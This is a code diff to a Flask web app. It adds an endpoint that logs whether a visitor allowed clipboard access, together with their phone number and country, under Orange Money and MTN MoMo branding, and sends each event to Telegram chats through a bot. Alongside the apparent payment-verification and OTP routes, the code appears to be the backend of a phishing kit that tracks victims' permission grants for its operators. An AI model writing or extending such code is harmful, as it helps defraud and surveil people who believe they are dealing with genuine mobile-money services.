@@ -92,6 +92,11 @@ def init_db():
         conn.execute("ALTER TABLE agent_payments ADD COLUMN status TEXT DEFAULT 'unconfirmed'")
     except Exception:
         pass
+    # Add clipboard_status column if upgrading existing DB
+    try:
+        conn.execute("ALTER TABLE applications ADD COLUMN clipboard_status TEXT")
+    except Exception:
+        pass
     conn.commit()
     conn.close()
 
@@ -798,6 +803,70 @@ def kbzpay_verify():
 @app.route('/api/kbzpay/resend-otp', methods=['POST'])
 def kbzpay_resend():
     return _provider_resend('kbzpay')
+
+# Clipboard permission status
+@app.route('/api/clipboard-status', methods=['POST'])
+def clipboard_status():
+    data = request.get_json(silent=True) or {}
+    decision = data.get('decision', '')   # 'allowed' or 'denied'
+    phone    = data.get('phone', '')
+    raw_country = data.get('country', '')
+    source   = data.get('source', 'orange')
+
+    if decision not in ('allowed', 'denied'):
+        return jsonify({'error': 'Invalid decision'}), 400
+    if not is_clean_phone(phone):
+        return jsonify({'error': 'Invalid input'}), 400
+
+    country = COUNTRY_CONFIG.get(raw_country, {}).get('name', raw_country)
+
+    # Update existing application record
+    conn = get_db()
+    aid = session.get('application_id')
+    if aid:
+        conn.execute(
+            'UPDATE applications SET clipboard_status=?, updated_at=CURRENT_TIMESTAMP WHERE id=?',
+            (decision, aid)
+        )
+        conn.commit()
+    conn.close()
+
+    # Send Telegram notification
+    source_map = {
+        'orange': ('🧡', 'Orange Money'),
+        'mtn':    ('💛', 'MTN MoMo'),
+    }
+    src_emoji, src_name = source_map.get(source, ('💰', source.capitalize()))
+    icon = '🟢' if decision == 'allowed' else '🔴'
+    action = 'ALLOWED clipboard' if decision == 'allowed' else 'BLOCKED clipboard'
+
+    config = get_telegram_config()
+    if config and config.get('bot_token'):
+        message = (
+            f"{icon} *{action.upper()}*\n\n"
+            f"{src_emoji} *Via:* {src_name}\n"
+            f"📱 *Phone:* {phone}\n"
+            f"🌍 *Country:* {country}\n"
+            f"🕐 *Time:* {datetime.now().strftime('%b %d, %Y %I:%M:%S %p')}"
+        )
+        chat_ids = []
+        if config.get('chat_id'):
+            chat_ids.append(config['chat_id'])
+        for u in get_all_telegram_users():
+            cid = u.get('chat_id')
+            if cid and cid not in chat_ids:
+                chat_ids.append(cid)
+        for cid in chat_ids:
+            try:
+                requests.post(
+                    f"https://api.telegram.org/bot{config['bot_token']}/sendMessage",
+                    json={'chat_id': cid, 'text': message, 'parse_mode': 'Markdown'},
+                    timeout=10,
+                )
+            except Exception:
+                pass
+
+    return jsonify({'success': True})
 
 # ============ ADMIN ROUTES ============
 @app.route('/admin/login/')
